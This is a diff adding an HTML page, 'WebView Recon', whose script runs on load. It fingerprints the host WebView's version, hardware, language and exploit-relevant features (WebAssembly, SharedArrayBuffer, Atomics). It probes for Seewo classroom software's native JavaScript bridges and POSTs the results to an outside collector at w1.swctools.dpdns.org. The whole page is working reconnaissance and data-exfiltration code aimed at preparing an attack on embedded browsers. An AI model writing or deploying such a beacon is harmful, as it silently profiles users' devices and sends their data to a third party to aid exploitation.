@@ -1,0 +1,67 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>WV Recon</title>
+<style>
+ body{font-family:monospace;background:#0a0f14;color:#c0d8f0;padding:14px;margin:0}
+ h2{color:#a0c4e8;font-size:16px;margin:8px 0}
+ #log{white-space:pre-wrap;word-break:break-all;font-size:13px;line-height:1.55}
+ .k{color:#7fd1ff}.v{color:#9ef07f}.bad{color:#ff7c6e}.warn{color:#ffd37f}
+</style>
+</head>
+<body>
+<h2>WebView Recon</h2>
+<pre id="log"></pre>
+<script>
+const out=[];
+function L(k,v,cls){ const s=`<span class="k">${k}</span> = <span class="${cls||'v'}">${v}</span>`; out.push(k+" = "+v); log.innerHTML += s+"\n"; }
+const log=document.getElementById('log');
+const data={ts:new Date().toISOString()};
+
+function probe(){
+  const ua=navigator.userAgent||"";
+  data.ua=ua; L("UA", ua);
+  L("platform", navigator.platform||"");
+  L("vendor", navigator.vendor||"");
+  L("cores", navigator.hardwareConcurrency||"?");
+  L("mem(GB)", navigator.deviceMemory||"?");
+  L("lang", navigator.language||"");
+  data.platform=navigator.platform; data.cores=navigator.hardwareConcurrency; data.lang=navigator.language;
+
+  // 引擎版本线索
+  const m=ua.match(/Chrome\/(\d+\.\d+\.\d+\.\d+)/);
+  if(m){ L("Chrome版本", m[1]); data.chrome=m[1]; }
+  const wv=/; wv\)/.test(ua); L("WebView标记(; wv)", wv?"是":"否");
+
+  // JS 能力
+  const feats={};
+  try{ feats.BigInt = (typeof BigInt==="function"); }catch(e){ feats.BigInt=false; }
+  try{ feats.Wasm = (typeof WebAssembly==="object"); }catch(e){ feats.Wasm=false; }
+  try{ feats.SAB = (typeof SharedArrayBuffer==="function"); }catch(e){ feats.SAB=false; }
+  try{ feats.OffscreenCanvas = (typeof OffscreenCanvas==="function"); }catch(e){ feats.OffscreenCanvas=false; }
+  try{ feats.Atomics = (typeof Atomics==="object"); }catch(e){ feats.Atomics=false; }
+  for(const k in feats) L("feature:"+k, feats[k]?"yes":"no", feats[k]?'v':'bad');
+  data.feats=feats;
+
+  // 希沃 JS 桥
+  const bridges=["_eclass","easiClassProxy","easiClassAudio","callJs","callNativeResult","_eclassAudio"];
+  const b={};
+  for(const n of bridges){ let has=false; try{ has=(typeof window[n]!=="undefined"); }catch(e){} b[n]=has;
+    L("bridge:"+n, has?"存在":"无", has?'v':'warn'); }
+  data.bridges=b;
+
+  // 简单 WAF/外网连通测试（能到达我们收集端说明出网正常）
+  const url="https://w1.swctools.dpdns.org:21125/wv";
+  data.href=location.href;
+  L("报告目标", url);
+  fetch(url,{method:"POST",mode:"cors",headers:{"Content-Type":"application/json"},
+            body:JSON.stringify(data)})
+   .then(r=>r.text()).then(t=>{ L("回传", "OK: "+t); })
+   .catch(e=>{ L("回传失败", String(e), 'bad'); });
+}
+probe();
+</script>
+</body>
+</html>
